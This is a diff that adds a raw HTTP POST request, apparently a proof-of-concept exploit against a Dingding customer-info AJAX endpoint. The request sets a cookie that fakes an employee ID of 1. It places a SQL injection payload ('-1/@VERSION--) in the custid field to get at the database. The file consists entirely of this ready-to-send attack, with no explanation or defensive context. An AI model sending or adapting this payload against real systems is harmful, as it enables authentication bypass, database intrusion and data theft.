@@ -1,0 +1,7 @@
+POST /m/Dingding/Ajax/AjaxCustomerInfoAtion.ashx HTTP/1.1
+Host: 
+Content-Type: application/x-www-form-urlencoded
+Content-Length: 37
+Cookie: UserCookie={"empId":"1"}
+
+method=getTitle&custid='-1/@VERSION--
